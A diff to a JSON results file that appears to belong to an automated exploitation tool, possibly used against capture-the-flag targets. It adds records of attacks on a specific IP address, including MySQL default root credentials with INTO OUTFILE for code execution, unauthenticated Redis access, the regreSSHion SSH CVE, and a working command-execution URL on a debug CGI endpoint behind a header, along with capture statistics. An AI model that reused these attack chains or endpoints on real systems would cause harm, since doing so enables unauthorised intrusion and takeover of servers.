@@ -5808,6 +5808,63 @@
       "target_fingerprint": {},
       "findings_count": 7,
       "rce_endpoint": ":3306"
+    },
+    {
+      "target": "100.27.244.17",
+      "timestamp": 1775243744.498324,
+      "duration": 0,
+      "exploit_used": "Service RCE: MySQL - Default creds (root:empty) + INTO OUTFILE",
+      "attack_chain": [
+        ":6379 Redis - Redis Unauthenticated Access",
+        ":22 SSH - CVE-2024-6387 regreSSHion (potential)",
+        "SERVICE: MySQL:3306 - Default creds (root:empty) + INTO OUTFILE"
+      ],
+      "services_found": [
+        "21/ftp",
+        "22/ssh",
+        "80/http",
+        "3306/mysql"
+      ],
+      "endpoints_found": [],
+      "secrets_extracted": [],
+      "params_that_worked": {},
+      "headers_required": [],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 7,
+      "rce_endpoint": ":3306"
+    },
+    {
+      "target": "100.27.244.17",
+      "timestamp": 1775265631.4331698,
+      "duration": 0,
+      "exploit_used": "HEADER_GATED X-Debug:ares-internal + c",
+      "attack_chain": [
+        ":22 SSH - CVE-2024-6387 regreSSHion (potential)"
+      ],
+      "services_found": [
+        "80/http",
+        "3306/mysql"
+      ],
+      "endpoints_found": [
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /.htpasswd",
+        "Endpoint: /admin",
+        "Endpoint: /admin/",
+        "Endpoint: /uploads/",
+        "Endpoint: /",
+        "Endpoint: /cgi-bin/.debug",
+        "Endpoint: /flag.txt"
+      ],
+      "secrets_extracted": [],
+      "params_that_worked": {
+        "cmd_param": "c"
+      },
+      "headers_required": [],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 11,
+      "rce_endpoint": "http://100.27.244.17:80/cgi-bin/.debug?c=id"
     }
   ],
   "strategies": {
@@ -5868,11 +5925,19 @@
       [
         ":6379 Redis - Redis Unauthenticated Access -> SERVICE: MySQL:3306 - Default creds (root:empty) + INTO OUTFILE",
         1
+      ],
+      [
+        ":6379 Redis - Redis Unauthenticated Access -> :22 SSH - CVE-2024-6387 regreSSHion (potential) -> SERVICE: MySQL:3306 - Default creds (root:empty) + INTO OUTFILE",
+        1
+      ],
+      [
+        ":22 SSH - CVE-2024-6387 regreSSHion (potential)",
+        1
       ]
     ],
-    "avg_capture_time": 1.91304,
-    "total_captures": 125,
+    "avg_capture_time": 1.8829133858267717,
+    "total_captures": 127,
     "fastest_capture": 0
   },
-  "updated": 1775242729.5713222
+  "updated": 1775265631.434517
 }
